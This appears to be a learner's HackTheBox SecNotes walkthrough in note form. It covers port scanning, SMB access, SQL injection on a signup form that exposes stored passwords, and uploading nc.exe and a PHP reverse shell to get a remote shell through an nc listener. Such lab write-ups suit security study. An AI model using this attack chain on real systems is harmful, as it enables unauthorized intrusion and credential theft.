@@ -1,0 +1,42 @@
+Windows subsystem for Linux is metho by which you can run linux/ubuntu on top of windows os.
+
+Using Secnotes by HackTheBox
+- nmap -A -T4 -p- ip
+- ![[Pasted image 20250503195935.png]]
+-  port 445 is open means there is samba fileshare configured and open so we can try connecting that
+- smbclient -L \\\\\\\\ip\\\\
+- access is denies so we need to find some other way
+- port 80 is configured to host iss means there is a login page
+- on browser go to that ip  we find a login page with option for login and signup so we will create our own credentials and signup 
+- after login we get a home page
+- it is note taking website we can add notes and test the website
+- on login page there is field for username and password login so we can try for sqlinjecion
+- it doesnot work so we have signup page as well so we will try sql injection there
+- sqlinjection successful here
+- we can see notes from all users after login
+- there we can see a password inside a note
+- new terminal 
+- psexec.py username:'password'@ip
+- psexec attack failed
+- smbclient \\\\\\\\ip\\\\new-site -U username 
+- it will ask for password input password
+- attack successful
+- ls
+- can try metasploit aspx file payload reverse shell execute attack but it doesnot work
+- new tab
+- locate nc.exe
+- cp location nc.exe
+- on smb
+- put nc.exe
+- new tab
+- create a php file with following code
+- ![[Pasted image 20250503202405.png]]
+- it is reverse shell in php
+- put rev.php
+- on kali
+- nc -nvlp 4444
+- go to http:ip:8808/rev.php
+- we got a terminal on nc
+- whoami
+- systeminfo
+- windefend
